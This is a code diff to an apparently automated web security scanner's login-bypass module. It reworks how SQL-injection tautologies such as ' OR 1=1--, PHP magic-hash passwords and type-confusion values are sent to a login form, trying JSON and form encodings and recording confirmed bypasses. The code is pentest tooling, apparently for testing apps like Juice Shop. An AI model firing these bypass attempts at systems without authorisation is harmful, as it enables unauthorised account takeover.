@@ -251,37 +251,68 @@ def main():
         form_action = url
 
     extras = _parse_extras(args.extra_fields)
-    json_mode = args.content_type == "json"
 
-    def _post(session, action, payload):
-        if json_mode:
-            return session.post(action, json=payload, timeout=_REQ_TIMEOUT,
-                                allow_redirects=False)
-        return session.post(action, data=payload, timeout=_REQ_TIMEOUT,
-                            allow_redirects=False)
+    # Content-type modes to try, in order. The default guess is form-encoded,
+    # but token-based REST logins (e.g. Juice Shop POST /rest/user/login) expect
+    # JSON and RESET a form-encoded POST (ConnectionResetError), which silently
+    # killed the canonical ' OR 1=1-- bypass check in the 2026-12-20 run. So we
+    # try BOTH content types per payload, each on a fresh connection, and keep
+    # the first that classifies as success. App-agnostic: no endpoint hardcoded.
+    _modes = ["json", "form"] if args.content_type == "json" else ["form", "json"]
+
+    def _fresh():
+        s = requests.Session()
+        s.headers["User-Agent"] = _UA
+        s.verify = False
+        return s
+
+    def _post_attempts(action, payload):
+        """Return [(resp_or_None, mode, err_or_None)] for each content-type mode.
+
+        A fresh connection per mode avoids a poisoned keep-alive socket after an
+        endpoint resets the previous request. One redirect is followed."""
+        out = []
+        for mode in _modes:
+            s = _fresh()
+            try:
+                if mode == "json":
+                    r = s.post(action, json=payload, timeout=_REQ_TIMEOUT,
+                               allow_redirects=False)
+                else:
+                    r = s.post(action, data=payload, timeout=_REQ_TIMEOUT,
+                               allow_redirects=False)
+            except Exception as e:
+                out.append((None, mode, str(e)[:160]))
+                continue
+            if r.status_code in (301, 302, 303) and r.headers.get("location"):
+                loc = urljoin(action, r.headers["location"])
+                if _in_scope(target, loc):
+                    try:
+                        r = s.get(loc, timeout=_REQ_TIMEOUT, allow_redirects=False)
+                    except Exception:
+                        pass
+            out.append((r, mode, None))
+        return out
 
     # Phase 2: Test bypass payloads
     # 2a0) SQL-injection authentication bypass (tautology in the username/email
     # field). Highest-value and app-agnostic; tried first.
     if user_field:
+        _sqli_hit = False
         for inj in _SQLI_AUTH_PAYLOADS:
             if time.time() > deadline:
                 break
             data = dict(extras)
             data[user_field] = inj
             data[pass_field] = "x"
-            try:
-                s = requests.Session()
-                s.headers["User-Agent"] = _UA
-                s.verify = False
-                r = _post(s, form_action, data)
-                if r.status_code in (301, 302, 303) and r.headers.get("location"):
-                    loc = urljoin(form_action, r.headers["location"])
-                    if _in_scope(target, loc):
-                        r = s.get(loc, timeout=_REQ_TIMEOUT, allow_redirects=False)
+            for r, mode, err in _post_attempts(form_action, data):
+                if r is None:
+                    trace.append({"technique": "sqli_auth_bypass", "payload": inj,
+                                  "mode": mode, "error": err})
+                    continue
                 success, note = _classify(r, baseline_len, baseline_markers)
                 trace.append({
-                    "technique": "sqli_auth_bypass", "payload": inj,
+                    "technique": "sqli_auth_bypass", "payload": inj, "mode": mode,
                     "status": r.status_code, "len": len(r.text or ""),
                     "success": success, "note": note,
                 })
@@ -292,15 +323,17 @@ def main():
                         "severity": "critical",
                         "url": form_action,
                         "evidence": (f"SQL injection in '{user_field}' "
-                                     f"({inj!r}) bypassed authentication. {note}"),
+                                     f"({inj!r}) bypassed authentication "
+                                     f"[{mode}]. {note}"),
                         "confirmed": True,
                     })
+                    _sqli_hit = True
                     break
-            except Exception as e:
-                trace.append({"technique": "sqli_auth_bypass", "payload": inj,
-                              "error": str(e)[:200]})
+            if _sqli_hit:
+                break
 
     # 2a) PHP magic hash payloads
+    _mh_hit = False
     for pwd in _MAGIC_HASH_MD5:
         if time.time() > deadline:
             break
@@ -308,21 +341,14 @@ def main():
         if user_field:
             data[user_field] = "admin"
         data[pass_field] = pwd
-
-        try:
-            s = requests.Session()
-            s.headers["User-Agent"] = _UA
-            s.verify = False
-            r = _post(s, form_action, data)
-            # Follow one redirect if present
-            if r.status_code in (301, 302, 303) and r.headers.get("location"):
-                loc = urljoin(form_action, r.headers["location"])
-                if _in_scope(target, loc):
-                    r = s.get(loc, timeout=_REQ_TIMEOUT, allow_redirects=False)
-
+        for r, mode, err in _post_attempts(form_action, data):
+            if r is None:
+                trace.append({"technique": "php_magic_hash", "password": pwd,
+                              "mode": mode, "error": err})
+                continue
             success, note = _classify(r, baseline_len, baseline_markers)
             trace.append({
-                "technique": "php_magic_hash", "password": pwd,
+                "technique": "php_magic_hash", "password": pwd, "mode": mode,
                 "status": r.status_code, "len": len(r.text or ""),
                 "success": success, "note": note,
             })
@@ -333,15 +359,16 @@ def main():
                     "severity": "critical",
                     "url": form_action,
                     "evidence": f"PHP magic hash '{pwd}' bypassed authentication "
-                                f"(loose == comparison with md5). {note}",
+                                f"(loose == comparison with md5) [{mode}]. {note}",
                     "confirmed": True,
                 })
+                _mh_hit = True
                 break
-        except Exception as e:
-            trace.append({"technique": "php_magic_hash", "password": pwd,
-                          "error": str(e)[:200]})
+        if _mh_hit:
+            break
 
     # 2b) Tautology / empty / type confusion payloads
+    _taut_hit = False
     for pwd in _TAUTOLOGY_PASSWORDS:
         if time.time() > deadline:
             break
@@ -349,20 +376,14 @@ def main():
         if user_field:
             data[user_field] = "admin"
         data[pass_field] = pwd
-
-        try:
-            s = requests.Session()
-            s.headers["User-Agent"] = _UA
-            s.verify = False
-            r = _post(s, form_action, data)
-            if r.status_code in (301, 302, 303) and r.headers.get("location"):
-                loc = urljoin(form_action, r.headers["location"])
-                if _in_scope(target, loc):
-                    r = s.get(loc, timeout=_REQ_TIMEOUT, allow_redirects=False)
-
+        for r, mode, err in _post_attempts(form_action, data):
+            if r is None:
+                trace.append({"technique": "tautology", "password": pwd,
+                              "mode": mode, "error": err})
+                continue
             success, note = _classify(r, baseline_len, baseline_markers)
             trace.append({
-                "technique": "tautology", "password": pwd,
+                "technique": "tautology", "password": pwd, "mode": mode,
                 "status": r.status_code, "len": len(r.text or ""),
                 "success": success, "note": note,
             })
@@ -372,37 +393,33 @@ def main():
                     "subtype": "tautology_bypass",
                     "severity": "critical",
                     "url": form_action,
-                    "evidence": f"Tautology value '{pwd}' bypassed authentication. {note}",
+                    "evidence": f"Tautology value '{pwd}' bypassed authentication "
+                                f"[{mode}]. {note}",
                     "confirmed": True,
                 })
+                _taut_hit = True
                 break
-        except Exception as e:
-            trace.append({"technique": "tautology", "password": pwd,
-                          "error": str(e)[:200]})
+        if _taut_hit:
+            break
 
     # 2c) Password-only form: test without username
     if user_field:
+        _po_hit = False
         for pwd in _MAGIC_HASH_MD5[:3]:
             if time.time() > deadline:
                 break
             data = dict(extras)
             data[pass_field] = pwd
-
-            try:
-                s = requests.Session()
-                s.headers["User-Agent"] = _UA
-                s.verify = False
-                r = _post(s, form_action, data)
-                if r.status_code in (301, 302, 303) and r.headers.get("location"):
-                    loc = urljoin(form_action, r.headers["location"])
-                    if _in_scope(target, loc):
-                        r = s.get(loc, timeout=_REQ_TIMEOUT, allow_redirects=False)
-
+            for r, mode, err in _post_attempts(form_action, data):
+                if r is None:
+                    trace.append({"technique": "password_only_magic_hash",
+                                  "password": pwd, "mode": mode, "error": err})
+                    continue
                 success, note = _classify(r, baseline_len, baseline_markers)
                 trace.append({
                     "technique": "password_only_magic_hash", "password": pwd,
-                    "status": r.status_code, "len": len(r.text or ""),
-                    "success": success, "note": note,
+                    "mode": mode, "status": r.status_code,
+                    "len": len(r.text or ""), "success": success, "note": note,
                 })
                 if success:
                     findings.append({
@@ -411,13 +428,14 @@ def main():
                         "severity": "critical",
                         "url": form_action,
                         "evidence": f"PHP magic hash '{pwd}' bypassed password-only "
-                                    f"authentication (no username submitted). {note}",
+                                    f"authentication (no username submitted) "
+                                    f"[{mode}]. {note}",
                         "confirmed": True,
                     })
+                    _po_hit = True
                     break
-            except Exception as e:
-                trace.append({"technique": "password_only_magic_hash",
-                              "password": pwd, "error": str(e)[:200]})
+            if _po_hit:
+                break
 
     # Phase 3: Forced browsing — test authed endpoints without cookie
     authed_eps = [u.strip() for u in (args.authed_endpoints or "").split(",")
